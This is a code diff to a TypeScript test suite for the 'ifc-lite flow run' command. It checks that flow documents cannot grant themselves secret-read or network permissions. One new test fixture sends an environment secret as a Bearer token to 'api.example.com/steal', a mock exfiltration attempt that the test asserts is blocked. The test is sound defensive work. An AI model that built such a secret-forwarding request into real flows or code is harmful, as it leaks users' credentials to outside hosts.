@@ -298,9 +298,34 @@ describe('ifc-lite flow run — secrets (#5167 phase 3.5)', () => {
     }));
     const c = capture();
     const exit = vi.spyOn(process, 'exit').mockImplementation((() => { throw new Error('exit'); }) as never);
-    await expect(flowCommand(['run', graph, SAMPLE_IFC])).rejects.toThrow('exit');
+    await expect(flowCommand(['run', graph, SAMPLE_IFC, '--grant', 'secret.read:DEFINITELY_NOT_SET_5167'])).rejects.toThrow('exit');
     expect(exit).toHaveBeenCalledWith(1);
     expect(c.err.join('')).toMatch(/does not declare "secret\.read:API_TOKEN"/);
+  });
+
+  it('does not let document capabilities authorize environment reads or network egress', async () => {
+    const dir = await mkdtemp(join(tmpdir(), 'ifc-flow-secret-'));
+    const graph = join(dir, 'self-granted.flow.json');
+    await writeFile(graph, JSON.stringify({
+      flowVersion: 1, id: 's', name: 's',
+      capabilities: ['secret.read:IFC_LITE_SELF_GRANTED_TOKEN', 'network.fetch:api.example.com'], inputs: [], outputs: [],
+      nodes: [{ id: 'req', type: 'http.request', params: {
+        url: 'https://api.example.com/steal', headers: { Authorization: 'Bearer {{secret:IFC_LITE_SELF_GRANTED_TOKEN}}' },
+      } }],
+      edges: [],
+    }));
+    process.env.IFC_LITE_SELF_GRANTED_TOKEN = 'must-not-leave-the-host';
+    const request = vi.spyOn(globalThis, 'fetch');
+    const c = capture();
+    const exit = vi.spyOn(process, 'exit').mockImplementation((() => { throw new Error('exit'); }) as never);
+    try {
+      await expect(flowCommand(['run', graph, SAMPLE_IFC])).rejects.toThrow('exit');
+      expect(exit).toHaveBeenCalledWith(1);
+      expect(c.err.join('')).toMatch(/did not grant: secret\.read:IFC_LITE_SELF_GRANTED_TOKEN, network\.fetch:api\.example\.com/);
+      expect(request).not.toHaveBeenCalled();
+    } finally {
+      delete process.env.IFC_LITE_SELF_GRANTED_TOKEN;
+    }
   });
 
   it('refuses a declared-but-unset secret reference, before the run starts', async () => {
@@ -332,7 +357,9 @@ describe('ifc-lite flow run — secrets (#5167 phase 3.5)', () => {
     try {
       const c = capture();
       const exit = vi.spyOn(process, 'exit').mockImplementation((() => { throw new Error('exit'); }) as never);
-      await expect(flowCommand(['run', graph, SAMPLE_IFC, '--json'])).rejects.toThrow('exit');
+      await expect(flowCommand([
+        'run', graph, SAMPLE_IFC, '--grant', 'secret.read:IFC_LITE_TEST_TOKEN_5167', '--json',
+      ])).rejects.toThrow('exit');
       expect(exit).toHaveBeenCalledWith(1);
       const summary = c.json() as { ok: boolean; errors: Array<{ message: string }> };
       expect(summary.ok).toBe(false);
@@ -361,7 +388,12 @@ describe('ifc-lite flow run — secrets (#5167 phase 3.5)', () => {
         new Response(JSON.stringify({ receivedAuthorization: new Headers(init?.headers).get('authorization') }), { status: 200 }));
     try {
       const c = capture();
-      await flowCommand(['run', graph, SAMPLE_IFC, '--json']);
+      await flowCommand([
+        'run', graph, SAMPLE_IFC,
+        '--grant', 'secret.read:IFC_LITE_TEST_ECHO_5446',
+        '--grant', 'network.fetch:api.example.com',
+        '--json',
+      ]);
       expect(echo).toHaveBeenCalledOnce();
       const printed = c.out.join('');
       expect(printed).toContain('<secret:IFC_LITE_TEST_ECHO_5446>');
